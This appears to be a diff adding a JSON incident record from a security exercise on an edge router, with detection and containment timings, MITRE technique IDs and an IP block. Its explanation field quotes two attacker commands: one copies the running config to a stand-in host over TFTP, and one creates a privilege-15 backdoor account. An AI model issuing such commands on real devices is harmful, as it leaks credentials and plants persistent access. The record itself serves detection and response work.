@@ -1,0 +1,22 @@
+{
+  "incident_id": "INC-FA7B6772E1",
+  "exercise_run_id": "EX-c6456803",
+  "target_asset": "AST-EDGE-RTR",
+  "mitre_technique_id": "T1602.002",
+  "mttd_sec": 1.4,
+  "mttc_sec": 18.4,
+  "mttr_sec": 18.4,
+  "containment_action": "block_ip 76.154.218.105 (executed)",
+  "residual_status": "mitigated",
+  "finding_id": null,
+  "mitre_technique_ids": [
+    "T1602.002",
+    "T1136.001"
+  ],
+  "severity": "critical",
+  "explanation": "'ec2-user' typed \"copy running-config tftp://attacker-server.com/device-config.txt\" on 52.53.165.221. The configuration contains passwords and the network layout. 'ec2-user' typed \"username attacker privilege 15 secret *\" on 52.53.165.221. A new account gives an attacker a permanent way back in.",
+  "detected_at": "2026-12-25T18:33:55.495176+00:00",
+  "contained_at": "2026-12-25T18:34:13.911511+00:00",
+  "resolved_at": "2026-12-25T18:34:13.911511+00:00",
+  "first_event_at": "2026-12-25T18:33:54.123000+00:00"
+}
